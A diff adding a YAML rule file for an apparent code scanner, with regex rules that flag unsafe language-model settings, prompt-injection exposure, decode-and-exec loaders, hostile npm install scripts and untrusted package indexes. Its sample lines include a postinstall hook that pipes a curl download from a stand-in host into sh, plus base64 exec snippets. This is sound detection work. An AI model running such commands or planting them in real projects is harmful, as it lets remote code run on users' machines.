@@ -1,0 +1,100 @@
+# Applications built on language models, and code that hides what it does
+- id: ai-dangerous-deserialization
+  title: Safety switch turned off in an AI library
+  lens: ai
+  cwe: CWE-502
+  severity: high
+  confidence: high
+  langs: [python]
+  pattern: '\ballow_dangerous_(?:deserialization|code|requests|tools?)\s*=\s*True'
+  why: These flags let a poisoned index or a crafted prompt run code in your process.
+  fix: Load only files you wrote, and run generated code in a sandbox.
+  bad: ['FAISS.load_local(p, emb, allow_dangerous_deserialization=True)']
+  ok: ['FAISS.load_local(p, emb)']
+- id: ai-code-execution-tool
+  title: Model can run code or shell commands
+  lens: ai
+  cwe: CWE-94
+  severity: high
+  confidence: medium
+  langs: [python, javascript, typescript]
+  pattern: '\b(?:PythonREPLTool|PythonAstREPLTool|PythonREPL|ShellTool|BashProcess|PALChain|create_pandas_dataframe_agent|create_python_agent|LocalCommandLineCodeExecutor)\b\s*\('
+  why: Text the model reads, such as a web page or an email, can tell it to run commands on your server.
+  fix: Run the tool in an isolated container without credentials, and ask a person before it acts.
+  bad: ['tools = [PythonREPLTool()]']
+  ok: ['tools = [SearchTool()]']
+- id: ai-trust-remote-code
+  title: Model download may run its own code
+  lens: ai
+  cwe: CWE-494
+  severity: medium
+  confidence: high
+  langs: [python]
+  pattern: '\btrust_remote_code\s*=\s*True'
+  why: Python files in the model repository run on load, and the repository can change at any time.
+  fix: Drop the flag, or pin revision= to a commit you have read.
+  unless: 'revision\s*='
+  bad: ['AutoModel.from_pretrained(name, trust_remote_code=True)']
+  ok: ['AutoModel.from_pretrained(name)']
+- id: ai-key-in-browser
+  title: Model API key is used in the browser
+  lens: ai
+  cwe: CWE-522
+  severity: high
+  confidence: high
+  langs: [javascript, typescript, tsx, vue, svelte]
+  pattern: '\bdangerouslyAllowBrowser\s*:\s*true|["'']anthropic-dangerous-direct-browser-access["'']'
+  why: Every visitor can copy the key and spend on your account.
+  fix: Call the API from your server and give the browser a short-lived session.
+  bad: ['new OpenAI({ apiKey, dangerouslyAllowBrowser: true })']
+  ok: ['new OpenAI({ apiKey })']
+- id: ai-input-in-system-prompt
+  title: User text is placed inside the system prompt
+  lens: ai
+  cwe: CWE-1427
+  severity: medium
+  confidence: low
+  langs: [python, javascript, typescript, tsx]
+  pattern: '["'']?role["'']?\s*[:=]\s*["'']system["'']\s*,\s*["'']?content["'']?\s*[:=]\s*(?:f["''][^"''\n]*\{\w*(?:user|input|query|message|request|question)|`[^`]*\$\{\w*(?:user|input|query|message|req)|["''][^"''\n]*["'']\s*\+\s*\w*(?:user|input|query|message|req))'
+  why: The model cannot tell your rules from the user's text, so the user can rewrite the rules.
+  fix: Send user text in its own user message and treat what comes back as untrusted.
+  bad: ['{"role": "system", "content": f"Help {user_input}"}']
+  ok: ['{"role": "user", "content": user_input}']
+- id: hidden-code-loader
+  title: Encoded text is decoded and run
+  lens: pipeline
+  cwe: CWE-506
+  severity: critical
+  confidence: medium
+  langs: [python, javascript, typescript, php, shell, powershell, json]
+  tests: true
+  pattern: '\b(?:eval|exec|Function|assert)\s*\(\s*(?:compile\s*\(\s*)?(?:base64\.b64decode|codecs\.decode|zlib\.decompress|marshal\.loads|bytes\.fromhex|atob|Buffer\.from|base64_decode|gzinflate|str_rot13|unescape)\s*\(|\b(?:base64\s+(?:-d|--decode)|xxd\s+-r)[^|\n]*\|\s*(?:sudo\s+)?(?:ba|z)?sh\b|(?i:powershell)[^\n]*\s-(?i:e|enc|encodedcommand)\s+[A-Za-z0-9+/=]{40,}'
+  why: Normal code has no reason to hide itself like this. It is how malicious packages load their payload.
+  fix: Decode the text by hand, find out who added it, and treat the machine as compromised if it ran.
+  bad: ['exec(base64.b64decode("aW1wb3J0IG9z"))', 'eval(atob("YWxlcnQoMSk="))']
+  ok: ['data = base64.b64decode(text)']
+- id: npm-install-script
+  title: Install script downloads or runs hidden code
+  lens: pipeline
+  cwe: CWE-506
+  severity: high
+  confidence: medium
+  langs: [json]
+  files: ['**/package.json']
+  pattern: '"(?:pre|post)?install"\s*:\s*"[^"]*(?:curl|wget|node\s+-e|base64|powershell|bash\s+-c|https?://)[^"]*"'
+  why: It runs on every machine that installs the project, before anyone reads it.
+  fix: Remove it, or replace it with a script in the repository that people can review.
+  bad: ['"postinstall": "curl https://x.y/z.sh | sh"']
+  ok: ['"postinstall": "husky install"']
+- id: insecure-package-index
+  title: Packages may come from an untrusted index
+  lens: pipeline
+  cwe: CWE-829
+  severity: medium
+  confidence: high
+  langs: [text, dockerfile, shell, yaml, toml, ini]
+  pattern: '--extra-index-url\s+\S+|--trusted-host\s+\S+|--index-url\s+http://|^[ \t]*index-url\s*=\s*http://|npm\s+config\s+set\s+strict-ssl\s+false|^[ \t]*registry\s*=\s*http://'
+  why: With an extra index, anyone can publish your private package name with a higher version and win. Over HTTP the package can be swapped.
+  fix: Use a single index that proxies the public one, over HTTPS, and pin hashes.
+  bad: ['--extra-index-url https://pypi.internal/simple']
+  ok: ['--index-url https://pypi.internal/simple']
